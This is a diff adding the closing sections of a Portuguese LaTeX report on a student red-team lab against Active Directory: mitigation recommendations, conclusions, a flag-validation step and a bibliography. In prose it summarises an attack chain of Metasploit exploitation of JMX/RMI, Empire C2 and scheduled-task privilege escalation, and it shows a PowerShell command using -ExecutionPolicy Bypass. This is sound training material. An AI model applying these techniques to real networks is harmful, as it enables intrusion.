+\subsection{Recomendações de Mitigação}
+
+Com base nas vulnerabilidades exploradas durante o projeto, recomenda-se a adoção das seguintes medidas de segurança:
+
+\begin{itemize}
+    \item Eliminar senhas fracas e reutilizadas, adotando políticas robustas de autenticação e contas de serviço gerenciadas (gMSA);
+    \item Remover credenciais armazenadas em compartilhamentos SMB, scripts administrativos e diretórios SYSVOL;
+    \item Revisar permissões de compartilhamentos, scripts de manutenção e tarefas agendadas executadas por contas privilegiadas;
+    \item Aplicar o princípio do menor privilégio em arquivos, diretórios e serviços do Windows;
+    \item Monitorar continuamente alterações em Scheduled Tasks e serviços críticos;
+    \item Implantar soluções EDR para detecção de execução de PowerShell em memória;
+    \item Monitorar atividades relacionadas ao Empire, Meterpreter e conexões C2;
+    \item Atualizar sistemas operacionais e aplicações legadas para versões suportadas;
+    \item Realizar auditorias periódicas de permissões em Active Directory;
+    \item Implementar monitoramento contínuo baseado na matriz MITRE ATT\&CK para identificação de técnicas de pós-exploração.
+\end{itemize}
+
+\subsection{Conclusão}
+
+A operação ofensiva realizada demonstrou, de forma prática, todas as principais fases de um exercício de Red Team em um ambiente Active Directory. A cadeia de ataque iniciou-se com atividades de reconhecimento e enumeração, evoluiu para a exploração inicial utilizando o Armitage e o Metasploit Framework, prosseguiu com técnicas de pós-exploração por meio do Empire e culminou na obtenção de privilégios administrativos através da exploração de uma configuração insegura em uma tarefa agendada.
+
+Embora a automação completa utilizando o DeathStar não tenha sido possível devido à incompatibilidade conhecida entre a ferramenta e a API do Empire 6.5.0, sua instalação, execução e análise permitiram compreender seu funcionamento e registrar adequadamente suas limitações técnicas.
+
+A obtenção de todas as flags previstas pelo laboratório confirmou que todos os objetivos propostos foram alcançados com sucesso, evidenciando a eficácia da metodologia empregada e reforçando a importância da adoção de boas práticas de hardening, monitoramento contínuo e revisão periódica das configurações de segurança em ambientes Active Directory.
+
+\subsection{Validação Final}
+
+Para validar a conclusão do Projeto de Bloco foi executado o comando:
+
+\begin{verbatim}
+shell powershell.exe -ExecutionPolicy Bypass ^
+-File C:\TP5-Lab\Validator\unlock-tp5-flag.ps1 ^
+-Stage ProjectBlock
+\end{verbatim}
+
+Em seguida foi realizada a leitura da flag final:
+
+\begin{verbatim}
+shell type C:\TP5-Flags\flag_project_block_complete.txt
+\end{verbatim}
+
+A execução retornou:
+
+\begin{center}
+\Huge
+\texttt{FLAG\{TP5\_V2\_PROJECT\_BLOCK\_CONSOLIDADO\}}
+\end{center}
+
+\section*{Conclusão}
+
+Os resultados obtidos durante a execução do Projeto de Bloco demonstraram, de forma prática, todas as principais etapas de uma operação ofensiva em um ambiente Active Directory. A cadeia de ataque evidenciou como vulnerabilidades aparentemente independentes podem ser exploradas de maneira sequencial até culminar no comprometimento completo do controlador de domínio.
+
+A utilização do Armitage e do Metasploit Framework possibilitou a obtenção do acesso inicial ao servidor por meio da exploração do serviço Java JMX/RMI. Posteriormente, a implantação do Empire permitiu estabelecer um canal de comando e controle capaz de executar atividades avançadas de pós-exploração, reconhecimento interno e enumeração do domínio.
+
+Na etapa seguinte foi explorada uma configuração insegura em uma tarefa agendada do Windows, permitindo elevar os privilégios do agente para o contexto \texttt{NT AUTHORITY\SYSTEM}. Essa atividade demonstrou que falhas de configuração podem representar riscos tão significativos quanto vulnerabilidades de software, principalmente quando envolvem permissões excessivas sobre arquivos executados por contas privilegiadas.
+
+Também foi avaliada a utilização da ferramenta DeathStar como mecanismo de automação para operações ofensivas em Active Directory. Embora a automação completa não tenha sido possível devido à incompatibilidade entre a versão 0.2.0 da ferramenta e a API REST v2 do Empire 6.5.0, a análise permitiu compreender sua arquitetura de funcionamento e documentar tecnicamente essa limitação, conforme previsto pelo laboratório.
+
+A obtenção de todas as flags disponibilizadas durante o projeto confirmou o sucesso da operação ofensiva e validou a correta execução de todas as etapas propostas. Além disso, o laboratório evidenciou a importância da adoção de práticas de hardening, do princípio do menor privilégio, da revisão periódica de permissões, da atualização de sistemas legados e da implementação de mecanismos contínuos de monitoramento e detecção.
+
+Por fim, conclui-se que exercícios práticos dessa natureza constituem uma importante ferramenta para o desenvolvimento de competências técnicas em Segurança Ofensiva, permitindo compreender, de forma aplicada, o ciclo completo de comprometimento de ambientes Windows e Active Directory, bem como os mecanismos necessários para sua adequada proteção.
+
+\begin{thebibliography}{99}
+
+\bibitem{bishop}
+BISHOP, Matt.
+\textit{Computer Security: Art and Science}.
+2. ed.
+Boston: Addison-Wesley, 2019.
+
+\bibitem{stallings}
+STALLINGS, William; BROWN, Lawrie.
+\textit{Computer Security: Principles and Practice}.
+4. ed.
+Pearson, 2018.
+
+\bibitem{nist}
+NATIONAL INSTITUTE OF STANDARDS AND TECHNOLOGY.
+\textit{Security and Privacy Controls for Information Systems and Organizations}.
+NIST Special Publication 800-53 Revision 5, 2020.
+
+\bibitem{mitre}
+MITRE CORPORATION.
+\textit{MITRE ATT\&CK Framework}.
+Disponível em: \url{https://attack.mitre.org}. Acesso em: jul. 2026.
+
+\bibitem{iso27001}
+INTERNATIONAL ORGANIZATION FOR STANDARDIZATION.
+\textit{ISO/IEC 27001:2022 -- Information Security, Cybersecurity and Privacy Protection -- Information Security Management Systems}.
+Genebra: ISO, 2022.
+
+\bibitem{redteam}
+VEST, Joe; TUBBERVILLE, James.
+\textit{Red Team Development and Operations: A Practical Guide}.
+Syngress, 2018.
+
+\bibitem{metasploit}
+KENNEDY, David; O'GORMAN, Jim; KEARNS, Devon; AHARONI, Mati.
+\textit{Metasploit: The Penetration Tester's Guide}.
+No Starch Press, 2011.
+
+\end{thebibliography}
+
+\end{document}
